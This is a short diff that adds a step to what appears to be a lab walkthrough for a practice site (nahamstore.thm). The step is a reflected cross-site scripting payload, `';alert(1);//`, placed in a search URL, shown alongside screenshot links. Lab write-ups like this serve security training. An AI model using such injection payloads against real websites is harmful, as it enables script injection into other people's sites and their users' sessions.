@@ -16,3 +16,7 @@ will use this payload over her
 <img width="1599" height="867" alt="22" src="https://github.com/user-attachments/assets/810738ee-8c1c-4769-b193-8a2523db5dbc" />
 
 <img width="1599" height="866" alt="2" src="https://github.com/user-attachments/assets/b256677d-8ec4-4cff-af5c-c66589f56279" />
+# 4
+http://nahamstore.thm/search?q=';alert(1);//
+=>';alert(1);//
+<img width="1599" height="822" alt="3" src="https://github.com/user-attachments/assets/fb28c018-635f-4afc-a320-6b7b56fef42b" />
